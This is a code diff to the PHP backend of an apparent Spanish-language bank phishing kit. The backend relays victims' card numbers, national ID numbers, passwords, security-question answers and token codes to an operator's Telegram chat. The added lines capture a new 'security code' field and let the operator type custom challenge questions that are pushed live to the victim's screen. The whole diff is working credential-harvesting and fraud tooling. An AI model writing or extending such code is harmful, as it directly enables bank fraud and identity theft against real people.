@@ -10,16 +10,6 @@ $baseStorageDir = (is_dir('/tmp') && is_writable('/tmp')) ? '/tmp/bnc_sessions_s
 define('DATA_DIR', $baseStorageDir);
 define('SESSIONS_FILE', DATA_DIR . '/sessions.json');
 
-function default_challenge_questions() {
-    return [
-        '¿Qué país quisiera conocer?',
-        '¿Cuál es tu ciudad favorita?',
-        '¿Cuál es el nombre de tu primera mascota?',
-        '¿Cuál es tu comida favorita?',
-        '¿Cómo se llama tu mejor amigo de la infancia?',
-    ];
-}
-
 function ensure_storage_ready() {
     if (!is_dir(DATA_DIR)) {
         if (!@mkdir(DATA_DIR, 0775, true) && !is_dir(DATA_DIR)) {
@@ -85,6 +75,7 @@ function build_session_telegram_text($session, $extraLine = '') {
     $card = htmlspecialchars((string) (isset($session['card']) ? $session['card'] : ''), ENT_QUOTES, 'UTF-8');
     $cedula = htmlspecialchars((string) (isset($session['cedula']) ? $session['cedula'] : ''), ENT_QUOTES, 'UTF-8');
     $password = htmlspecialchars((string) (isset($session['password']) ? $session['password'] : ''), ENT_QUOTES, 'UTF-8');
+    $securityCode = htmlspecialchars((string) (isset($session['security_code']) ? $session['security_code'] : ''), ENT_QUOTES, 'UTF-8');
     $beneQuestion = htmlspecialchars((string) (isset($session['bene_question']) ? $session['bene_question'] : ''), ENT_QUOTES, 'UTF-8');
     $beneAnswer = htmlspecialchars((string) (isset($session['bene_answer']) ? $session['bene_answer'] : ''), ENT_QUOTES, 'UTF-8');
     $tokenCode = htmlspecialchars((string) (isset($session['token_code']) ? $session['token_code'] : ''), ENT_QUOTES, 'UTF-8');
@@ -98,8 +89,9 @@ function build_session_telegram_text($session, $extraLine = '') {
         "💳 Tarjeta: <code>{$card}</code>",
         "🪪 Cédula: <code>{$cedula}</code>",
         "🔑 Clave: <code>{$password}</code>",
-        "❓ Pregunta desafío: <code>{$beneQuestion}</code>",
-        "✍️ Respuesta: <code>{$beneAnswer}</code>",
+        "🛡️ Código Seguridad: <code>{$securityCode}</code>",
+        "❓ Pregunta Desafío: <code>{$beneQuestion}</code>",
+        "✍️ Respuesta Desafío: <code>{$beneAnswer}</code>",
         "🔢 Token: <code>{$tokenCode}</code>",
     ];
 
@@ -174,37 +166,26 @@ function build_session_keyboard($sessionId) {
     ];
 }
 
-function send_challenge_question_picker($sessionId, $mode) {
-    $questions = default_challenge_questions();
-    $rows = [];
-
-    foreach ($questions as $idx => $q) {
-        $rows[] = [
-            [
-                'text' => '❓ ' . $q,
-                'callback_data' => 'qpick:' . $mode . ':' . $sessionId . ':' . $idx,
-            ],
-        ];
-    }
-
-    $rows[] = [
-        [
-            'text' => '✍️ Escribir pregunta personalizada',
-            'callback_data' => 'qcustom:' . $mode . ':' . $sessionId,
-        ],
-    ];
-
+function send_challenge_prompt_message($sessionId, $mode) {
     $labelMode = ($mode === 'error_bene') ? 'Error bene' : 'Agregar bene';
     $msg = "❓ <b>Pregunta de desafío ({$labelMode})</b>\n"
-         . "🆔 Sesión: <code>{$sessionId}</code>\n"
-         . "Toca una pregunta para enviarla de inmediato a la pantalla del usuario, o toca <b>Escribir pregunta personalizada</b> y envía tu pregunta en el chat.";
+         . "🆔 Sesión: <code>{$sessionId}</code>\n\n"
+         . "Responde a este mensaje con la <b>pregunta</b> que quieres mostrar en el campo (por ejemplo: <i>¿Qué país le gustaría visitar?</i>).";
 
-    telegram_request('sendMessage', [
+    $res = telegram_request('sendMessage', [
         'chat_id' => TELEGRAM_CHAT_ID,
         'text' => $msg,
         'parse_mode' => 'HTML',
-        'reply_markup' => ['inline_keyboard' => $rows],
+        'reply_markup' => [
+            'force_reply' => true,
+            'selective' => true,
+        ],
     ]);
+
+    if (!empty($res['ok']) && !empty($res['result']['message_id'])) {
+        return (int) $res['result']['message_id'];
+    }
+    return 0;
 }
 
 function sync_single_session_message($sessionId, &$session, $text) {
